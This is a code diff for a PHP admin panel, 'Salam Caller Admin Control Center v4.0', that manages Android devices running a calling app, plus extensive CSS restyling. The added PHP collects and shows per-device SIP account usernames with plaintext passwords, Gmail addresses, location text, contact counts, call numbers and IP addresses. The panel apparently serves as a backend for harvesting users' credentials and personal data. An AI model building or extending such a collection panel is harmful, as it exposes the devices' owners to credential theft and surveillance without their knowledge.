@@ -45,6 +45,11 @@ function icon_svg(string $name, int $size = 18): string
         'eye' => '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>',
         'check' => '<polyline points="20 6 9 17 4 12"/>',
         'copy' => '<rect x="9" y="9" width="13" height="13" rx="2" ry="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/>',
+        'arrow-left' => '<line x1="19" y1="12" x2="5" y2="12"/><polyline points="12 19 5 12 12 5"/>',
+        'calendar' => '<rect x="3" y="4" width="18" height="18" rx="2" ry="2"/><line x1="16" y1="2" x2="16" y2="6"/><line x1="8" y1="2" x2="8" y2="6"/><line x1="3" y1="10" x2="21" y2="10"/>',
+        'key' => '<path d="M21 2l-2 2m-7.61 7.61a5.5 5.5 0 1 1-7.778 7.778 5.5 5.5 0 0 1 7.777-7.777zm0 0L15.5 7.5m0 0l3 3L22 7l-3-3m-3.5 3.5L19 4"/>',
+        'sparkles' => '<path d="M12 3l1.912 5.813a2 2 0 0 0 1.275 1.275L21 12l-5.813 1.912a2 2 0 0 0-1.275 1.275L12 21l-1.912-5.813a2 2 0 0 0-1.275-1.275L3 12l5.813-1.912a2 2 0 0 0 1.275-1.275L12 3z"/>',
+        'home' => '<path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/>',
     ];
     $body = $paths[$name] ?? $paths['grid'];
     return '<svg width="' . $s . '" height="' . $s . '" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">' . $body . '</svg>';
@@ -123,8 +128,8 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         } elseif ($act === 'save_update') {
             $enabled = !empty($_POST['update_enabled']) ? '1' : '0';
             $force = !empty($_POST['update_force']) ? '1' : '0';
-            $verCode = max(1, (int)($_POST['update_version_code'] ?? 3));
-            $verName = trim((string)($_POST['update_version_name'] ?? '3.0'));
+            $verCode = max(1, (int)($_POST['update_version_code'] ?? 4));
+            $verName = trim((string)($_POST['update_version_name'] ?? '4.0'));
             $title = trim((string)($_POST['update_title'] ?? 'New Update Available'));
             $message = trim((string)($_POST['update_message'] ?? ''));
             $rawUrl = trim((string)($_POST['update_download_url'] ?? ''));
@@ -291,6 +296,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                     delete_chat_stored_file((string)($cf['file_path'] ?? ''));
                 }
                 $pdo->prepare('DELETE FROM live_chat_messages WHERE device_id = ?')->execute([$targetDev]);
+                $pdo->prepare('DELETE FROM notification_deliveries WHERE device_id = ?')->execute([$targetDev]);
                 $flash = "Device {$targetDev} deleted successfully.";
             }
         } elseif ($act === 'chat_reply') {
@@ -379,10 +385,12 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             $nId = max(0, (int)($_POST['notif_id'] ?? 0));
             if ($nId > 0) {
                 $pdo->prepare('DELETE FROM notifications WHERE id = ?')->execute([$nId]);
+                $pdo->prepare('DELETE FROM notification_deliveries WHERE notif_id = ?')->execute([$nId]);
                 $flash = 'Notification removed from inbox history.';
             }
         } elseif ($act === 'clear_all_notifications') {
             $pdo->exec('DELETE FROM notifications');
+            $pdo->exec('DELETE FROM notification_deliveries');
             $flash = 'All notification history cleared.';
         } elseif ($act === 'clear_reports' || $act === 'reset_tg_counts') {
             $pdo->exec('DELETE FROM call_reports');
@@ -463,6 +471,13 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 set_setting($pdo, 'admin_password_hash', password_hash($newPass, PASSWORD_DEFAULT));
                 $flash = 'Admin password updated.';
             }
+        } elseif ($act === 'mark_devices_seen') {
+            $maxSer = (int)$pdo->query('SELECT COALESCE(MAX(device_serial), 0) FROM devices')->fetchColumn();
+            set_setting($pdo, 'admin_seen_serial', (string)$maxSer);
+            if (!empty($_POST['ajax'])) {
+                json_response(['ok' => true, 'admin_seen_serial' => $maxSer]);
+            }
+            $flash = 'All new device notifications marked as seen.';
         }
     }
 }
@@ -470,6 +485,158 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 $isAuthed = !empty($_SESSION['salam_admin_auth']);
 $hasPass = has_admin_password($pdo);
 $token = csrf_token();
+
+function build_device_permissions_flags(array $dRow): array
+{
+    $loc = trim((string)($dRow['location_text'] ?? ''));
+    $net = trim((string)($dRow['network_info'] ?? ''));
+    $gmail = trim((string)($dRow['gmail'] ?? ''));
+    $sip = trim((string)($dRow['sip_username'] ?? ''));
+    $contactsCnt = (int)($dRow['contacts_count'] ?? 0);
+    $callsSum = (int)($dRow['total_connected_calls'] ?? 0) + (int)($dRow['total_failed_calls'] ?? 0);
+    $lastNum = trim((string)($dRow['last_call_number'] ?? ''));
+
+    return [
+        'network' => ($net !== '' && stripos($net, 'Unknown') === false && stripos($net, 'Offline') === false),
+        'contacts' => ($contactsCnt > 0),
+        'gps' => ($loc !== '' && stripos($loc, 'TZ:') !== 0 && stripos($loc, 'Region:') !== 0),
+        'gmail' => ($gmail !== ''),
+        'sip' => ($sip !== ''),
+        'calls' => ($callsSum > 0 || $lastNum !== ''),
+    ];
+}
+
+function build_sip_accounts_cards(PDO $pdo, array $devicesRows, int $cutoff): array
+{
+    $devMap = [];
+    foreach ($devicesRows as $dr) {
+        $devMap[(string)$dr['device_id']] = $dr;
+    }
+
+    $cards = [];
+    $seenKeys = [];
+    $sipAccRows = $pdo->query('SELECT * FROM device_sip_accounts ORDER BY is_active DESC, updated_at DESC, id DESC')->fetchAll();
+
+    foreach ($sipAccRows as $sa) {
+        $did = (string)$sa['device_id'];
+        $dr = $devMap[$did] ?? null;
+        $user = trim((string)($sa['username'] ?? ''));
+        $domain = trim((string)($sa['domain'] ?? ''));
+        $pass = (string)($sa['password'] ?? '');
+        $port = max(1, (int)($sa['port'] ?? 5060));
+        $tr = trim((string)($sa['transport'] ?? 'UDP')) ?: 'UDP';
+        $disp = trim((string)($sa['display_name'] ?? ''));
+        if ($user === '' && $domain === '') continue;
+
+        $dedupKey = strtolower($did . '|' . $user . '@' . $domain . ':' . $port);
+        $seenKeys[$dedupKey] = true;
+
+        $online = $dr ? (((int)$dr['is_online'] === 1) && ((int)$dr['last_seen_at'] >= $cutoff)) : false;
+        $updTs = (int)($sa['updated_at'] ?? ($dr['last_seen_at'] ?? 0));
+        $cards[] = [
+            'device_id' => $did,
+            'device_serial' => $dr ? (int)$dr['device_serial'] : 0,
+            'device_model' => $dr ? (string)($dr['device_model'] ?: 'Android Device') : 'Unknown Device',
+            'app_version' => $dr ? (string)($dr['app_version'] ?: '4.0') : '4.0',
+            'ip_address' => $dr ? (string)(!empty($dr['ip_address']) ? $dr['ip_address'] : '—') : '—',
+            'is_online' => $online,
+            'display_name' => $disp !== '' ? $disp : ($dr ? trim((string)($dr['sip_display_name'] ?? '')) : ''),
+            'domain' => $domain,
+            'username' => $user,
+            'password' => $pass,
+            'port' => $port,
+            'transport' => $tr,
+            'balance' => $dr ? (string)($dr['sip_balance'] ?: '—') : '—',
+            'is_active' => ((int)($sa['is_active'] ?? 0) === 1),
+            'updated_at' => $updTs,
+            'updated_human' => $updTs > 0 ? date('d M Y, h:i:s A', $updTs) : '—',
+            'updated_date' => $updTs > 0 ? date('Y-m-d', $updTs) : '',
+        ];
+    }
+
+    foreach ($devicesRows as $dr) {
+        $did = (string)$dr['device_id'];
+        $rawList = [];
+        if (!empty($dr['sip_accounts_json'])) {
+            $parsed = json_decode((string)$dr['sip_accounts_json'], true);
+            if (is_array($parsed)) $rawList = $parsed;
+        }
+        foreach ($rawList as $sa) {
+            if (!is_array($sa)) continue;
+            $user = trim((string)($sa['username'] ?? $sa['sip_user'] ?? ''));
+            $domain = trim((string)($sa['domain'] ?? $sa['server'] ?? $sa['sip_server'] ?? ''));
+            $port = max(1, (int)($sa['port'] ?? $sa['sip_port'] ?? 5060));
+            if ($user === '' && $domain === '') continue;
+            $dedupKey = strtolower($did . '|' . $user . '@' . $domain . ':' . $port);
+            if (isset($seenKeys[$dedupKey])) continue;
+            $seenKeys[$dedupKey] = true;
+            $online = ((int)$dr['is_online'] === 1) && ((int)$dr['last_seen_at'] >= $cutoff);
+            $updTs = (int)($dr['last_login_at'] ?: $dr['last_seen_at']);
+            $cards[] = [
+                'device_id' => $did,
+                'device_serial' => (int)$dr['device_serial'],
+                'device_model' => (string)($dr['device_model'] ?: 'Android Device'),
+                'app_version' => (string)($dr['app_version'] ?: '4.0'),
+                'ip_address' => (string)(!empty($dr['ip_address']) ? $dr['ip_address'] : '—'),
+                'is_online' => $online,
+                'display_name' => trim((string)($sa['display_name'] ?? $sa['displayName'] ?? $dr['sip_display_name'] ?? '')),
+                'domain' => $domain,
+                'username' => $user,
+                'password' => (string)($sa['password'] ?? $dr['sip_password'] ?? ''),
+                'port' => $port,
+                'transport' => trim((string)($sa['transport'] ?? $sa['sip_transport'] ?? $dr['sip_transport'] ?? 'UDP')) ?: 'UDP',
+                'balance' => (string)($sa['balance'] ?? $dr['sip_balance'] ?: '—'),
+                'is_active' => (!empty($sa['is_active']) || !empty($sa['isActive'])),
+                'updated_at' => $updTs,
+                'updated_human' => $updTs > 0 ? date('d M Y, h:i:s A', $updTs) : '—',
+                'updated_date' => $updTs > 0 ? date('Y-m-d', $updTs) : '',
+            ];
+        }
+
+        $sipRawUser = trim((string)($dr['sip_username'] ?? ''));
+        $sipDomain = trim((string)($dr['sip_server'] ?? ''));
+        $sipUserOnly = $sipRawUser;
+        if (strpos($sipRawUser, '@') !== false) {
+            [$uPart, $dPart] = explode('@', $sipRawUser, 2);
+            $sipUserOnly = trim($uPart);
+            if ($sipDomain === '') $sipDomain = trim($dPart);
+        }
+        $sipPort = max(1, (int)($dr['sip_port'] ?: 5060));
+        if ($sipUserOnly !== '' && $sipDomain !== '') {
+            $dedupKey = strtolower($did . '|' . $sipUserOnly . '@' . $sipDomain . ':' . $sipPort);
+            if (!isset($seenKeys[$dedupKey])) {
+                $seenKeys[$dedupKey] = true;
+                $online = ((int)$dr['is_online'] === 1) && ((int)$dr['last_seen_at'] >= $cutoff);
+                $updTs = (int)($dr['last_login_at'] ?: $dr['last_seen_at']);
+                $cards[] = [
+                    'device_id' => $did,
+                    'device_serial' => (int)$dr['device_serial'],
+                    'device_model' => (string)($dr['device_model'] ?: 'Android Device'),
+                    'app_version' => (string)($dr['app_version'] ?: '4.0'),
+                    'ip_address' => (string)(!empty($dr['ip_address']) ? $dr['ip_address'] : '—'),
+                    'is_online' => $online,
+                    'display_name' => trim((string)($dr['sip_display_name'] ?? '')),
+                    'domain' => $sipDomain,
+                    'username' => $sipUserOnly,
+                    'password' => (string)($dr['sip_password'] ?? ''),
+                    'port' => $sipPort,
+                    'transport' => trim((string)($dr['sip_transport'] ?: 'UDP')),
+                    'balance' => (string)($dr['sip_balance'] ?: '—'),
+                    'is_active' => true,
+                    'updated_at' => $updTs,
+                    'updated_human' => $updTs > 0 ? date('d M Y, h:i:s A', $updTs) : '—',
+                    'updated_date' => $updTs > 0 ? date('Y-m-d', $updTs) : '',
+                ];
+            }
+        }
+    }
+
+    usort($cards, function (array $a, array $b): int {
+        if ($a['is_active'] !== $b['is_active']) return $b['is_active'] <=> $a['is_active'];
+        return $b['updated_at'] <=> $a['updated_at'];
+    });
+    return $cards;
+}
 
 function build_devices_inspector_map(PDO $pdo, array $devicesRows, int $cutoff): array
 {
@@ -491,33 +658,43 @@ function build_devices_inspector_map(PDO $pdo, array $devicesRows, int $cutoff):
             }
         }
         $devSipPass = (string)($dRow['sip_password'] ?? '');
-        if ($devSipPass === '' && !empty($sipList)) {
+        $devSipDisp = trim((string)($dRow['sip_display_name'] ?? ''));
+        if (($devSipPass === '' || $devSipDisp === '') && !empty($sipList)) {
             foreach ($sipList as $sa) {
-                if (is_array($sa) && (!empty($sa['is_active']) || !empty($sa['isActive'])) && !empty($sa['password'])) {
-                    $devSipPass = (string)$sa['password'];
+                if (!is_array($sa)) continue;
+                if (!empty($sa['is_active']) || !empty($sa['isActive'])) {
+                    if ($devSipPass === '' && !empty($sa['password'])) $devSipPass = (string)$sa['password'];
+                    if ($devSipDisp === '' && !empty($sa['display_name'] ?? $sa['displayName'] ?? '')) $devSipDisp = trim((string)($sa['display_name'] ?? $sa['displayName'] ?? ''));
                     break;
                 }
             }
-            if ($devSipPass === '') {
+            if ($devSipPass === '' || $devSipDisp === '') {
                 foreach ($sipList as $sa) {
-                    if (is_array($sa) && !empty($sa['password'])) {
-                        $devSipPass = (string)$sa['password'];
-                        break;
-                    }
+                    if (!is_array($sa)) continue;
+                    if ($devSipPass === '' && !empty($sa['password'])) $devSipPass = (string)$sa['password'];
+                    if ($devSipDisp === '' && !empty($sa['display_name'] ?? $sa['displayName'] ?? '')) $devSipDisp = trim((string)($sa['display_name'] ?? $sa['displayName'] ?? ''));
                 }
             }
         }
+        $instTs = (int)($dRow['installed_at'] ?? 0);
+        $lastLoginTs = (int)($dRow['last_login_at'] ?? 0);
+        $sipRawUser = (string)($dRow['sip_username'] ?? '');
+        $sipUserOnly = strpos($sipRawUser, '@') !== false ? explode('@', $sipRawUser, 2)[0] : $sipRawUser;
+        $perms = build_device_permissions_flags($dRow);
+
         $map[$did] = [
             'device_id' => $did,
             'device_serial' => (int)$dRow['device_serial'],
             'device_model' => (string)($dRow['device_model'] ?: 'Android Device'),
             'device_manufacturer' => (string)($dRow['device_manufacturer'] ?? ''),
             'android_version' => (string)($dRow['android_version'] ?? ''),
-            'app_version' => (string)($dRow['app_version'] ?: '3.0'),
+            'app_version' => (string)($dRow['app_version'] ?: '4.0'),
             'ip_address' => (string)(!empty($dRow['ip_address']) ? $dRow['ip_address'] : (!empty($dRow['network_info']) ? $dRow['network_info'] : '—')),
             'network_info' => (string)($dRow['network_info'] ?: '—'),
-            'sip_username' => (string)($dRow['sip_username'] ?? ''),
+            'sip_username' => $sipRawUser,
+            'sip_user_only' => $sipUserOnly,
             'sip_password' => $devSipPass,
+            'sip_display_name' => $devSipDisp,
             'sip_server' => (string)($dRow['sip_server'] ?: 'sip.amarip.net'),
             'sip_port' => (int)($dRow['sip_port'] ?: 5060),
             'sip_transport' => (string)($dRow['sip_transport'] ?: 'UDP'),
@@ -525,7 +702,10 @@ function build_devices_inspector_map(PDO $pdo, array $devicesRows, int $cutoff):
             'is_online' => ((int)$dRow['is_online'] === 1 && (int)$dRow['last_seen_at'] >= $cutoff),
             'last_seen_at' => (int)$dRow['last_seen_at'],
             'last_seen_human' => (int)$dRow['last_seen_at'] > 0 ? date('d M Y, h:i:s A', (int)$dRow['last_seen_at']) : 'Never',
-            'registered_at_human' => (int)($dRow['registered_at'] ?? 0) > 0 ? date('d M Y, h:i:s A', (int)$dRow['registered_at']) : '—',
+            'installed_at' => $instTs,
+            'installed_date' => $instTs > 0 ? date('Y-m-d', $instTs) : '',
+            'registered_at_human' => $instTs > 0 ? date('d M Y, h:i:s A', $instTs) : '—',
+            'last_login_human' => $lastLoginTs > 0 ? date('d M Y, h:i:s A', $lastLoginTs) : ((int)$dRow['last_seen_at'] > 0 ? date('d M Y, h:i:s A', (int)$dRow['last_seen_at']) : '—'),
             'active_call' => ((int)($dRow['active_call'] ?? 0) === 1 && (int)$dRow['last_seen_at'] >= $cutoff),
             'active_call_number' => (string)($dRow['active_call_number'] ?? ''),
             'active_call_channel' => (string)($dRow['active_call_channel'] ?? ''),
@@ -535,6 +715,8 @@ function build_devices_inspector_map(PDO $pdo, array $devicesRows, int $cutoff):
             'last_call_time' => (string)($dRow['last_call_time'] ?? ''),
             'contacts_count' => (int)($dRow['contacts_count'] ?? 0),
             'gmail' => (string)($dRow['gmail'] ?? ''),
+            'location_text' => (string)($dRow['location_text'] ?? ''),
+            'perms' => $perms,
             'sip_accounts' => $sipList,
         ];
     }
@@ -548,13 +730,20 @@ if ($isAuthed && isset($_GET['ajax']) && $_GET['ajax'] === 'live_state') {
 
     $onlineCnt = 0;
     $activeCallCnt = 0;
+    $sipLoggedInCntAjax = 0;
     $devicesByIdAjax = [];
+    $devInspectorAjax = build_devices_inspector_map($pdo, $devicesRows, $cutoff);
     foreach ($devicesRows as $dr) {
+        $didAjax = (string)$dr['device_id'];
         $on = ((int)$dr['is_online'] === 1) && ((int)$dr['last_seen_at'] >= $cutoff);
         if ($on) $onlineCnt++;
         if ($on && (int)$dr['active_call'] === 1) $activeCallCnt++;
-        $devicesByIdAjax[(string)$dr['device_id']] = $dr;
+        $hasSipAjax = trim((string)($dr['sip_username'] ?? '')) !== '' || !empty($devInspectorAjax[$didAjax]['sip_accounts']);
+        if ($hasSipAjax) $sipLoggedInCntAjax++;
+        $devicesByIdAjax[$didAjax] = $dr;
     }
+    $offlineCntAjax = max(0, count($devicesRows) - $onlineCnt);
+    $noSipCntAjax = max(0, count($devicesRows) - $sipLoggedInCntAjax);
 
     $chatStatsRows = $pdo->query("
         SELECT device_id, COUNT(*) AS msg_count,
@@ -651,13 +840,47 @@ if ($isAuthed && isset($_GET['ajax']) && $_GET['ajax'] === 'live_state') {
         }
     }
 
+    $seenSerial = (int)get_setting($pdo, 'admin_seen_serial', '0');
+    $maxSerial = 0;
+    $newDevicesCnt = 0;
+    $todayStart = strtotime(date('Y-m-d 00:00:00', $now));
+    $todayNewCnt = 0;
+    $todayActiveCnt = 0;
+    foreach ($devicesRows as $dr) {
+        $ser = (int)$dr['device_serial'];
+        if ($ser > $maxSerial) $maxSerial = $ser;
+        if ($ser > $seenSerial) $newDevicesCnt++;
+        if ((int)($dr['installed_at'] ?? 0) >= $todayStart) $todayNewCnt++;
+        if ((int)($dr['last_seen_at'] ?? 0) >= $todayStart) $todayActiveCnt++;
+    }
+    $sipCardsAjax = build_sip_accounts_cards($pdo, $devicesRows, $cutoff);
+    $notifDeliveriesAjax = [];
+    try {
+        foreach ($pdo->query('SELECT notif_id, COUNT(*) AS cnt FROM notification_deliveries GROUP BY notif_id')->fetchAll() as $ndRow) {
+            $notifDeliveriesAjax[(string)(int)$ndRow['notif_id']] = (int)$ndRow['cnt'];
+        }
+    } catch (Throwable $ignored) {}
+    $activeNotifRowAjax = $pdo->query('SELECT id FROM notifications WHERE is_active = 1 ORDER BY id DESC LIMIT 1')->fetch();
+    $activeNotifIdAjax = $activeNotifRowAjax ? (int)$activeNotifRowAjax['id'] : 0;
+
     json_response([
         'ok' => true,
         'server_time' => $now,
         'total_devices' => count($devicesRows),
         'online_devices' => $onlineCnt,
+        'offline_devices' => $offlineCntAjax,
+        'sip_logged_in_devices' => $sipLoggedInCntAjax,
+        'no_sip_devices' => $noSipCntAjax,
         'live_active_calls' => $activeCallCnt,
         'total_unread_chat' => $totalUnread,
+        'max_device_serial' => $maxSerial,
+        'admin_seen_serial' => $seenSerial,
+        'new_devices_count' => $newDevicesCnt,
+        'today_new_count' => $todayNewCnt,
+        'today_active_count' => $todayActiveCnt,
+        'sip_accounts_count' => count($sipCardsAjax),
+        'active_notif_id' => $activeNotifIdAjax,
+        'notif_deliveries' => $notifDeliveriesAjax,
         'tg_stats' => [
             'serial' => (int)get_setting($pdo, 'tg_report_serial', '0'),
             'total' => (int)get_setting($pdo, 'tg_count_total', '0'),
@@ -672,7 +895,7 @@ if ($isAuthed && isset($_GET['ajax']) && $_GET['ajax'] === 'live_state') {
         'threads' => $threadsOut,
         'active_chat_device' => $reqChatDev,
         'active_messages' => $activeMsgs,
-        'devices_inspector' => build_devices_inspector_map($pdo, $devicesRows, $cutoff),
+        'devices_inspector' => $devInspectorAjax,
     ]);
 }
 ?>
@@ -681,15 +904,15 @@ if ($isAuthed && isset($_GET['ajax']) && $_GET['ajax'] === 'live_state') {
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Salam Caller • Admin Control Center</title>
+<title>Salam Caller • Admin Control Center v4.0</title>
 <style>
 :root {
-    --bg: #f0f4f9;
+    --bg: #eef3f9;
     --surface: #ffffff;
-    --surface-soft: #f6f9fd;
+    --surface-soft: #f7faff;
     --surface-tile: #eef3fa;
-    --text: #111827;
-    --muted: #5f6368;
+    --text: #0f172a;
+    --muted: #64748b;
     --border: #e2e8f0;
     --blue: #0b57d0;
     --cobalt: #1a73e8;
@@ -708,21 +931,45 @@ html { scroll-behavior: smooth; }
 body {
     margin: 0;
     font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Inter, sans-serif;
-    background: var(--bg);
+    background: radial-gradient(circle at top right, #e0ecff 0%, var(--bg) 42%, #e9eef7 100%);
     color: var(--text);
     line-height: 1.45;
     min-height: 100vh;
+}
+
+/* Keyframes & Premium Micro-Animations */
+@keyframes slideUpFade {
+    from { opacity: 0; transform: translateY(14px) scale(0.985); }
+    to { opacity: 1; transform: translateY(0) scale(1); }
+}
+@keyframes badgePop {
+    0% { transform: scale(0.6); opacity: 0; }
+    65% { transform: scale(1.16); opacity: 1; }
+    100% { transform: scale(1); opacity: 1; }
+}
+@keyframes pulseRing {
+    0% { box-shadow: 0 0 0 0 rgba(217, 48, 37, 0.55); }
+    70% { box-shadow: 0 0 0 9px rgba(217, 48, 37, 0); }
+    100% { box-shadow: 0 0 0 0 rgba(217, 48, 37, 0); }
+}
+@keyframes softGlow {
+    0%, 100% { box-shadow: 0 4px 14px rgba(11, 87, 208, 0.14); }
+    50% { box-shadow: 0 8px 24px rgba(11, 87, 208, 0.28); }
+}
+.anim-in {
+    animation: slideUpFade 0.34s cubic-bezier(0.22, 1, 0.36, 1) both;
 }
 
 /* Unified App Top Bar */
 .appbar {
     position: sticky;
     top: 0;
-    z-index: 50;
-    background: rgba(255, 255, 255, 0.92);
-    backdrop-filter: blur(12px);
-    border-bottom: 1px solid var(--border);
-    padding: 12px 20px;
+    z-index: 60;
+    background: rgba(255, 255, 255, 0.88);
+    backdrop-filter: blur(16px);
+    -webkit-backdrop-filter: blur(16px);
+    border-bottom: 1px solid rgba(226, 232, 240, 0.85);
+    padding: 10px 16px;
 }
 .appbar-inner {
     max-width: 1380px;
@@ -731,9 +978,9 @@ body {
     flex-wrap: wrap;
     align-items: center;
     justify-content: space-between;
-    gap: 12px;
+    gap: 10px;
 }
-.brand-row { display: flex; align-items: center; gap: 12px; }
+.brand-row { display: flex; align-items: center; gap: 11px; cursor: pointer; }
 .brand-avatar {
     width: 44px;
     height: 44px;
@@ -741,110 +988,363 @@ body {
     object-fit: cover;
     border: 2px solid var(--blue);
     background: #dbeafe;
+    box-shadow: 0 4px 10px rgba(11,87,208,0.18);
 }
-.brand-title { font-size: 18px; font-weight: 800; letter-spacing: -0.2px; margin: 0; }
-.brand-sub { font-size: 12px; color: var(--muted); font-weight: 600; }
+.brand-title { font-size: 17px; font-weight: 800; letter-spacing: -0.25px; margin: 0; display: flex; align-items: center; gap: 7px; flex-wrap: wrap; }
+.pill-v4 {
+    background: linear-gradient(135deg, #0b57d0, #5e5ce6);
+    color: #fff;
+    padding: 2px 9px;
+    border-radius: 999px;
+    font-size: 11px;
+    font-weight: 800;
+    letter-spacing: 0.3px;
+    box-shadow: 0 2px 8px rgba(11, 87, 208, 0.25);
+}
+.brand-sub { font-size: 11.5px; color: var(--muted); font-weight: 600; }
 
 .live-clock-pill {
     display: inline-flex;
     align-items: center;
     gap: 6px;
-    padding: 6px 12px;
+    padding: 6px 11px;
     border-radius: 999px;
-    background: rgba(11, 87, 208, 0.09);
+    background: rgba(11, 87, 208, 0.08);
     color: var(--blue);
-    font-size: 12px;
+    font-size: 11.5px;
     font-weight: 700;
     font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
 }
 
-.appbar-actions { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
+.appbar-actions { display: flex; flex-wrap: wrap; gap: 7px; align-items: center; }
+
+.nav-bell-btn {
+    position: relative;
+    width: 38px;
+    height: 38px;
+    border-radius: 50%;
+    border: 1px solid var(--border);
+    background: #fff;
+    color: var(--blue);
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    transition: transform 0.16s ease, background 0.16s ease;
+}
+.nav-bell-btn:hover { transform: scale(1.06); background: #eff6ff; }
+.nav-bell-badge {
+    position: absolute;
+    top: -4px;
+    right: -4px;
+    min-width: 19px;
+    height: 19px;
+    padding: 0 5px;
+    border-radius: 999px;
+    background: var(--crimson);
+    color: #fff;
+    font-size: 10.5px;
+    font-weight: 800;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    border: 2px solid #fff;
+    animation: badgePop 0.35s cubic-bezier(0.22, 1, 0.36, 1), pulseRing 2s infinite;
+}
 
 .shell {
     max-width: 1380px;
-    margin: 18px auto;
-    padding: 0 16px 56px;
+    margin: 16px auto;
+    padding: 0 14px 64px;
 }
 
-/* Circular Tinted Icon Badge (Matches Android Settings & Developer About!) */
+/* Circular Tinted Icon Badge */
 .icon-badge {
-    width: 42px;
-    height: 42px;
+    width: 44px;
+    height: 44px;
     border-radius: 50%;
     display: inline-flex;
     align-items: center;
     justify-content: center;
     flex-shrink: 0;
+    position: relative;
     background: color-mix(in srgb, var(--c, var(--blue)) 14%, transparent);
     color: var(--c, var(--blue));
+    transition: transform 0.22s cubic-bezier(0.22, 1, 0.36, 1);
 }
 .icon-badge-sm { width: 32px; height: 32px; }
-.icon-badge-lg { width: 48px; height: 48px; }
+.icon-badge-lg { width: 52px; height: 52px; }
 
-/* Unified Grid Tiles Navigation Hub */
-.hub-grid {
+/* Notification Count Badge on Top-Right of Grid Icons */
+.icon-notif-badge {
+    position: absolute;
+    top: -6px;
+    right: -7px;
+    min-width: 22px;
+    height: 22px;
+    padding: 0 6px;
+    border-radius: 999px;
+    background: var(--crimson);
+    color: #fff;
+    font-size: 11px;
+    font-weight: 800;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    border: 2px solid #fff;
+    box-shadow: 0 3px 8px rgba(0, 0, 0, 0.18);
+    animation: badgePop 0.4s cubic-bezier(0.22, 1, 0.36, 1);
+    z-index: 2;
+}
+.icon-notif-badge.pulse {
+    animation: badgePop 0.4s cubic-bezier(0.22, 1, 0.36, 1), pulseRing 2s infinite;
+}
+.icon-notif-badge.badge-blue { background: var(--blue); }
+.icon-notif-badge.badge-green { background: var(--emerald); }
+.icon-notif-badge.badge-amber { background: var(--amber); }
+.icon-notif-badge.badge-indigo { background: var(--indigo); }
+.icon-notif-badge.badge-cyan { background: var(--cyan); }
+
+/* Mobile-First Launcher Grid Hub */
+.global-search-wrap {
+    position: relative;
+    margin-bottom: 16px;
+}
+.global-search-wrap input {
+    width: 100%;
+    padding: 13px 16px 13px 44px;
+    border-radius: 20px;
+    border: 1.5px solid rgba(203, 213, 225, 0.8);
+    background: rgba(255, 255, 255, 0.94);
+    font-size: 14px;
+    font-weight: 600;
+    box-shadow: 0 4px 16px rgba(15, 23, 42, 0.04);
+    margin-bottom: 0;
+}
+.global-search-icon {
+    position: absolute;
+    left: 15px;
+    top: 50%;
+    transform: translateY(-50%);
+    color: var(--blue);
+    display: flex;
+    pointer-events: none;
+}
+
+.launcher-grid {
     display: grid;
-    grid-template-columns: repeat(auto-fit, minmax(135px, 1fr));
-    gap: 10px;
+    grid-template-columns: repeat(4, minmax(0, 1fr));
+    gap: 13px;
     margin-bottom: 20px;
 }
-.hub-tile {
+@media (max-width: 1024px) {
+    .launcher-grid { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+}
+@media (max-width: 640px) {
+    .launcher-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 10px; }
+}
+.launcher-card {
+    position: relative;
     background: var(--surface);
-    border: 2px solid transparent;
-    border-radius: 20px;
-    padding: 14px 10px;
+    border: 1.5px solid rgba(226, 232, 240, 0.9);
+    border-radius: 24px;
+    padding: 18px 12px 15px;
     display: flex;
     flex-direction: column;
     align-items: center;
-    justify-content: center;
-    gap: 8px;
-    cursor: pointer;
     text-align: center;
+    gap: 9px;
+    cursor: pointer;
     font-family: inherit;
     color: var(--text);
-    box-shadow: 0 2px 8px rgba(15, 23, 42, 0.04);
-    transition: transform 0.14s ease, border-color 0.14s ease, background 0.14s ease;
+    box-shadow: 0 3px 12px rgba(15, 23, 42, 0.04);
+    transition: transform 0.24s cubic-bezier(0.22, 1, 0.36, 1), box-shadow 0.24s ease, border-color 0.2s ease, background 0.2s ease;
+    animation: slideUpFade 0.38s cubic-bezier(0.22, 1, 0.36, 1) both;
 }
-.hub-tile:hover { transform: translateY(-2px); background: #fafcff; }
-.hub-tile.active {
+.launcher-card:nth-child(1) { animation-delay: 0.02s; }
+.launcher-card:nth-child(2) { animation-delay: 0.05s; }
+.launcher-card:nth-child(3) { animation-delay: 0.08s; }
+.launcher-card:nth-child(4) { animation-delay: 0.11s; }
+.launcher-card:nth-child(5) { animation-delay: 0.14s; }
+.launcher-card:nth-child(6) { animation-delay: 0.17s; }
+.launcher-card:nth-child(7) { animation-delay: 0.20s; }
+.launcher-card:nth-child(8) { animation-delay: 0.23s; }
+.launcher-card:nth-child(9) { animation-delay: 0.26s; }
+.launcher-card:nth-child(10) { animation-delay: 0.29s; }
+.launcher-card:nth-child(11) { animation-delay: 0.32s; }
+.launcher-card:nth-child(12) { animation-delay: 0.35s; }
+.launcher-card:hover {
+    transform: translateY(-4px);
+    border-color: rgba(11, 87, 208, 0.35);
+    box-shadow: 0 12px 26px rgba(11, 87, 208, 0.11);
+    background: #ffffff;
+}
+.launcher-card:hover .icon-badge {
+    transform: scale(1.1);
+}
+.launcher-card:active {
+    transform: scale(0.96);
+}
+.launcher-card.has-alert {
+    border-color: rgba(217, 48, 37, 0.35);
+    background: linear-gradient(180deg, #fff5f5 0%, #ffffff 42%);
